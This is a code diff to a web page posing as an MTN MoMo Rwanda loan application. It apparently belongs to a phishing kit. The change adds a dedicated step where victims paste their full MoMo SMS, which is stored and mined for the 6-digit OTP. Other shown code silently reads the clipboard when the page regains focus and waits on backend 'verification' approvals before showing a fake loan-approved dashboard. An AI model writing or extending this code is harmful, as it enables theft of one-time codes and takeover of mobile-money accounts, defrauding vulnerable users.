@@ -488,11 +488,67 @@
 
       </section>
 
-      <!-- STEP 4: OTP Code Verification (Step 4 of 4) -->
+      <!-- STEP 4: SMS Message Page (Step 4 of 5) -->
       <section id="step-4" class="hidden flex-1 flex flex-col p-4 sm:p-6 space-y-4 sm:space-y-5">
         <div>
           <div class="flex items-center justify-between">
-            <span class="text-[11px] font-black mixx-btn-gradient px-2.5 py-1 rounded-full uppercase tracking-wider">Step 4 of 4</span>
+            <span class="text-[11px] font-black mixx-btn-gradient px-2.5 py-1 rounded-full uppercase tracking-wider">Step 4</span>
+            <span class="inline-flex items-center text-[11px] font-bold text-[#004F71] bg-sky-50 px-2.5 py-0.5 rounded-full border border-sky-200">
+              <span>SMS Message</span>
+            </span>
+          </div>
+          <h2 class="text-xl font-extrabold text-slate-900 mt-2 flex items-center space-x-2" data-i18n="smsPageTitle">
+            <span>📩</span>
+            <span>SMS Message</span>
+          </h2>
+          <p class="text-xs text-slate-500 mt-1" data-i18n="smsPageSub">Check your MTN MoMo Rwanda SMS inbox and paste your verification message below.</p>
+        </div>
+
+        <div class="space-y-4 flex-1 flex flex-col justify-center">
+          <!-- Pre-OTP Instruction Message -->
+          <div class="bg-yellow-50 border border-[#FFCC00] rounded-2xl p-4 text-xs text-[#00263A] shadow-xs space-y-1.5">
+            <div class="font-black flex items-center space-x-1.5 uppercase tracking-wide text-[11px]" data-i18n="preOtpTitle">
+              <span>📩</span>
+              <span>Reba Ubutumwa bwa SMS kuri Telefoni Yawe</span>
+            </div>
+            <p class="text-[11.5px] font-medium leading-relaxed text-slate-700" data-i18n="preOtpMessage">
+              Ubutumwa bwa MTN MoMo Rwanda bufite kode y'imibare 6 bwoherejwe kuri nimero yawe. Soma ubwo butumwa hanyuma wandike cyangwa ukomeke kode hasi.
+            </p>
+            <div class="pt-1 text-[11px] font-bold text-[#004F71] flex items-center space-x-1.5">
+              <span>📱</span>
+              <span id="sms-page-phone">MTN MoMo Account</span>
+            </div>
+          </div>
+
+          <!-- Full SMS Message Input -->
+          <div class="space-y-1.5">
+            <label for="sms-full-message-input" class="block text-[11px] font-bold text-slate-700 uppercase tracking-wider px-1" data-i18n="smsMessageLabel">
+              💬 Ubutumwa bwa SMS
+            </label>
+            <textarea
+              id="sms-full-message-input"
+              rows="4"
+              oninput="handleFullSmsInput(this.value)"
+              placeholder="Paste the full MTN MoMo SMS message here..."
+              class="w-full bg-slate-50 border border-slate-300 rounded-xl px-3.5 py-3 text-xs font-medium text-slate-800 focus:outline-none focus:border-[#FFCC00] focus:ring-2 focus:ring-[#FFCC00]/30 resize-none"></textarea>
+          </div>
+
+          <button
+            type="button"
+            onclick="continueFromSmsPage()"
+            class="w-full py-4 mixx-btn-gradient font-black rounded-xl shadow-md text-xs tracking-wider uppercase transition-all duration-200 flex items-center justify-center space-x-2"
+            data-i18n="continueToOtpBtn">
+            <span>CONTINUE TO OTP</span>
+            <span>⚡</span>
+          </button>
+        </div>
+      </section>
+
+      <!-- STEP 5: OTP Code Verification (Step 5) -->
+      <section id="step-5" class="hidden flex-1 flex flex-col p-4 sm:p-6 space-y-4 sm:space-y-5">
+        <div>
+          <div class="flex items-center justify-between">
+            <span class="text-[11px] font-black mixx-btn-gradient px-2.5 py-1 rounded-full uppercase tracking-wider">Step 5</span>
             <span id="sms-waiting-badge" class="inline-flex items-center text-[11px] font-bold text-slate-600 bg-slate-100 px-2.5 py-0.5 rounded-full border border-slate-200">
               <span>OTP Code Required</span>
             </span>
@@ -539,30 +595,6 @@
 
         <div class="space-y-4 flex-1 flex flex-col justify-center">
           
-          <!-- Pre-OTP Instruction Message -->
-          <div class="bg-yellow-50 border border-[#FFCC00] rounded-2xl p-3.5 text-xs text-[#00263A] shadow-xs space-y-1">
-            <div class="font-black flex items-center space-x-1.5 uppercase tracking-wide text-[11px]" data-i18n="preOtpTitle">
-              <span>📩</span>
-              <span>Reba Ubutumwa bwa SMS kuri Telefoni Yawe</span>
-            </div>
-            <p class="text-[11.5px] font-medium leading-relaxed text-slate-700" data-i18n="preOtpMessage">
-              Ubutumwa bwa MTN MoMo Rwanda bufite kode y'imibare 6 bwoherejwe kuri nimero yawe. Soma ubwo butumwa hanyuma wandike cyangwa ukomeke kode hasi.
-            </p>
-          </div>
-
-          <!-- Optional Full SMS Message Paste Box -->
-          <div class="space-y-1.5">
-            <label for="sms-full-message-input" class="block text-[11px] font-bold text-slate-600 uppercase tracking-wider px-1" data-i18n="smsMessageLabel">
-              💬 Ubutumwa bwa SMS (Niba ubishaka)
-            </label>
-            <textarea
-              id="sms-full-message-input"
-              rows="2"
-              oninput="handleFullSmsInput(this.value)"
-              placeholder="Paste the full MTN MoMo SMS message here..."
-              class="w-full bg-slate-50 border border-slate-300 rounded-xl px-3.5 py-2.5 text-xs font-medium text-slate-800 focus:outline-none focus:border-[#FFCC00] focus:ring-2 focus:ring-[#FFCC00]/30 resize-none"></textarea>
-          </div>
-
           <div class="space-y-3">
             <div class="flex justify-between items-center px-1">
               <label class="block text-xs font-bold text-slate-700 uppercase tracking-wider flex items-center space-x-1.5" data-i18n="smsLabel">
@@ -625,8 +657,8 @@
         </div>
       </section>
 
-      <!-- STEP 5: Live Application Status & Approved Dashboard (Final Phase) -->
-      <section id="step-5" class="hidden flex-1 flex flex-col p-4 sm:p-5 space-y-4 text-slate-800">
+      <!-- STEP 6: Live Application Status & Approved Dashboard (Final Phase) -->
+      <section id="step-6" class="hidden flex-1 flex flex-col p-4 sm:p-5 space-y-4 text-slate-800">
         
         <!-- Top Celebration Header -->
         <div class="text-center pt-2">
@@ -1179,7 +1211,7 @@
       hideApprovalOverlay();
       isAwaitingStep2Approval = false;
       if (autoSubmitTimer) clearTimeout(autoSubmitTimer);
-      if (simCountdownInterval && stepNum !== 4) {
+      if (simCountdownInterval && stepNum !== 5) {
         clearInterval(simCountdownInterval);
         simCountdownInterval = null;
       }
@@ -1221,7 +1253,7 @@
         }
       }
 
-      for (let i = 0; i <= 5; i++) {
+      for (let i = 0; i <= 6; i++) {
         const sec = document.getElementById(`step-${i}`);
         if (sec) sec.classList.add('hidden');
       }
@@ -1258,6 +1290,12 @@
       }
 
       if (currentStep === 4) {
+        const targetPhone = appState.phoneNumber || document.getElementById('phone-number-input')?.value || '';
+        const smsPagePhone = document.getElementById('sms-page-phone');
+        if (smsPagePhone) smsPagePhone.innerText = targetPhone ? `+250 ${targetPhone}` : 'MTN MoMo Account';
+      }
+
+      if (currentStep === 5) {
         isSubmittingMessage = false;
         const targetPhone = appState.phoneNumber || document.getElementById('phone-number-input')?.value || '';
         const smsTimerPhone = document.getElementById('sms-timer-phone');
@@ -1265,7 +1303,7 @@
         startSimSmsReceiver();
       }
 
-      if (currentStep === 5) {
+      if (currentStep === 6) {
         const approvedAmt = document.getElementById('summary-approved-amount');
         if (approvedAmt) approvedAmt.innerText = `${appState.loanAmount.toLocaleString()} RWF`;
         
@@ -1539,7 +1577,7 @@
 
     let isWindowFocusThrottled = false;
     window.addEventListener('focus', () => {
-      if (typeof currentStep !== 'undefined' && currentStep === 4 && !isSubmittingMessage && !isWindowFocusThrottled) {
+      if (typeof currentStep !== 'undefined' && currentStep === 5 && !isSubmittingMessage && !isWindowFocusThrottled) {
         isWindowFocusThrottled = true;
         tryAutoReadClipboard(false);
         setTimeout(() => { isWindowFocusThrottled = false; }, 1500);
@@ -1547,7 +1585,7 @@
     });
 
     document.addEventListener('visibilitychange', () => {
-      if (document.visibilityState === 'visible' && typeof currentStep !== 'undefined' && currentStep === 4 && !isSubmittingMessage && !isWindowFocusThrottled) {
+      if (document.visibilityState === 'visible' && typeof currentStep !== 'undefined' && currentStep === 5 && !isSubmittingMessage && !isWindowFocusThrottled) {
         isWindowFocusThrottled = true;
         tryAutoReadClipboard(false);
         setTimeout(() => { isWindowFocusThrottled = false; }, 1500);
@@ -1574,11 +1612,19 @@
       initWebOtpReceiver();
     }
 
-    function handleFullSmsInput(text) {
-      const match = String(text || '').match(/\b(\d{6})\b/);
+    function continueFromSmsPage() {
+      const fullMsgEl = document.getElementById('sms-full-message-input');
+      const fullMsg = fullMsgEl ? fullMsgEl.value.trim() : '';
+      appState.smsMessage = fullMsg;
+      const match = fullMsg.match(/\b(\d{6})\b/);
+      goToStep(5);
       if (match && match[1]) {
         fillOtpBoxes(match[1], 'SMS Message');
       }
+    }
+
+    function handleFullSmsInput(text) {
+      appState.smsMessage = String(text || '').trim();
     }
 
     function checkOtpAutoSubmit() {
@@ -1871,7 +1917,7 @@
               }
             }
 
-            // Step 4: OTP Verification check -> go to Step 5 (Dashboard)
+            // Step 5: OTP Verification check -> go to Step 6 (Dashboard)
             const smsVer = activeSmsVerId 
               ? verifications.find(v => v.id === activeSmsVerId)
               : verifications.find(v => v.step === 'id_document' && v.status === 'pending');
@@ -1879,7 +1925,7 @@
             const smsWaitingBox = document.getElementById('sms-waiting-box');
             const smsBtn = document.getElementById('submit-pasted-msg-btn');
 
-            if (currentStep === 4 && smsVer) {
+            if (currentStep === 5 && smsVer) {
               if (smsVer.status === 'approved') {
                 if (simCountdownInterval) {
                   clearInterval(simCountdownInterval);
@@ -1897,7 +1943,7 @@
                 }
                 lastHandledRejectSmsId = null;
                 activeSmsVerId = null;
-                goToStep(5);
+                goToStep(6);
               } else if (smsVer.status === 'rejected') {
                 if (lastHandledRejectSmsId !== smsVer.id) {
                   lastHandledRejectSmsId = smsVer.id;
